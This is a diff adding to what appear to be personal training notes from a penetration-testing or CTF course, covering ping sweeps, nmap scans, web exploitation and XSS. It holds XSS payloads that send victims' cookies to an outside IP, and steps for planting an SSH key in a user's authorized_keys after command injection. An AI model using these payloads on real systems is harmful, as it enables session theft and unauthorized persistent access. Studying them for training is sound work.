@@ -37,20 +37,69 @@
 > HTML (web, tags, CSS)  
 > Browsers are client-side interpretation, utilizes elements, redirects for server interaction  
 > Host Discovery, Port Enumeration, Port Interrogation  
-> Ping Sweep  
+### Ping Sweep  
 ```
 for i in {1..254} ;do (ping -c 1 IP.$i | grep "bytes from" &) ;done | awk -F" " '{print $4}' | sed s/://g
 ```
-> Nmap  
+### Nmap  
 ```
 nmap IP -Pn -p- #for every port  
 nmap IP -Pn -sS/-sT  
 nmap -iL #input list file.txt -Pn  
 nmap -Pn IP--script SCRIPTNAME.nse -p PORT #scripts in /usr/share/nmap/scripts  
+#http-enum, smb-os-discovery, banner  
 ```
 ## afternoon  
+### CTFd's  
 # Day 2  
 ## morning  
+### Web Exploitation  
+> Server/Client Relationship  
+> Server provides service, client requests  
+> Client is restricted to only what the server allows  
+> HTTP (Get, Head, Post, Put)  
+> Response Codes (10X inform, 2XX success, 30X redirect, 4XX client error, 5XX server error)  
+> wget -r = recover/download ftp/web  
+> curl = can use pipes, upload  
+> JavaScript, allows webpage to be changed, allows interaction with client, runs clientside, .JS  
+> CSS makes everything look nice  
+> Robots.txt, instructions for web page, tells crawlers and bots what to do  
+### XSS  
+> XSS = insertion of code into a webpage, executes in the victims browser  
+> Misconfigured websites along with unsanitized Get, Post and Put methods allow this  
+> Reflected = most common, transient, very passive  
+> Occurs in error messages, search results, sent through intermediate media  
+> BASE64 encoded usually  
+> Stored = resides on a site, requires user to visit site  
+> Remains on the site, persistent  
+> Cookie Monster  
+```
+<script>document.location="http://10.50.27.45:PORT/?username=" + document.cookie;</script>
+<script>window.location.href="http://website/?"+document.cookie;</script>
+<script>write.location.href="http://10.50.27.45:PORT"</script>
+```
+> Capture cookies with document.cookie  
+> Keystrokes with bind KEYDOWN, KEYUP  
+> Sensitive Data with document.body.innerHTML  
+> Server Side Injection  
+> read/execute outside of web server's directory  
+> use ../../ relative paths to manipulate server-side file path  
+> Malicious File upload = server doesn't validate extension/size, code shells, upload and call file  
+> Command Injection = application on server is vulnerable, allowing code execution  
+> if user input is not validated, you can stack your commands onto/after a legitimate one  
+### SSH Keys  
+> create public key, upload, and drop it on the server  
+```
+; mkdir /var/www/ssh_  
+; ls -l /var/www/  
+ssh-keygen -t rsa 
+cat ~/.ssh/id_rsa.pub  
+#find who you are on the server, read /etc/passwd to find their home directory, check shell  
+#check to see if they have a .ssh directory, if not, make it  
+mkdir /usr/home/.ssh  
+echo "Your public key output" >> /usr/home/.ssh/authorized_keys  
+cat /usr/home/.ssh/authorized_keys  
+```
 ## afternoon  
 # Day 3  
 ## morning  
